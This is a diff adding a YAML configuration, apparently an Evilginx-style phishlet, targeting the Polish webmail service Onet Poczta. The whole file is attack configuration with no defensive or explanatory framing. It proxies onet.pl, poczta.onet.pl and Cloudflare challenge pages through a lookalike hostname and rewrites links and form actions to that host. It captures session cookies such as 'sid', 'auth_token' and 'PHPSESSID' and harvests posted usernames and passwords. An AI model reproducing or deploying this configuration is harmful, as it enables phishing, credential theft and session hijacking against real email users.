@@ -1,0 +1,39 @@
+name: 'poczta-onet'
+author: '@user'
+min_ver: '2.3.0'
+
+proxy_hosts:
+  - {phish_sub: '', orig_sub: '', domain: 'onet.pl', session: true, is_landing: true}
+  - {phish_sub: 'poczta', orig_sub: 'poczta', domain: 'onet.pl', session: true, is_landing: false}
+  - {phish_sub: 'api', orig_sub: 'api', domain: 'onet.pl', session: false, is_landing: false}
+  - {phish_sub: 'challenges', orig_sub: 'challenges', domain: 'cloudflare.com', session: false, is_landing: false}
+
+sub_filters:
+  - {triggers_on: 'onet.pl', orig_sub: '', domain: 'onet.pl', search: 'https://onet.pl', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'onet.pl', orig_sub: 'poczta', domain: 'onet.pl', search: 'https://poczta.onet.pl', replace: 'https://poczta.{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'onet.pl', orig_sub: '', domain: 'onet.pl', search: 'action="https://onet.pl', replace: 'action="https://{hostname}', mimes: ['text/html']}
+  - {triggers_on: 'onet.pl', orig_sub: 'challenges', domain: 'cloudflare.com', search: 'challenges.cloudflare.com', replace: 'challenges.{hostname}', mimes: ['text/html', 'application/javascript']}
+
+auth_tokens:
+  - domain: '.onet.pl'
+    keys: ['sid', 'user', 'auth_token', 'rememberMe']
+  - domain: '.poczta.onet.pl'
+    keys: ['PHPSESSID', 'session_id']
+
+credentials:
+  username:
+    key: 'username'
+    search: '(.*)'
+    type: 'post'
+  username_alt:
+    key: 'login'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'password'
+    search: '(.*)'
+    type: 'post'
+
+login:
+  domain: 'poczta.onet.pl'
+  path: '/login'
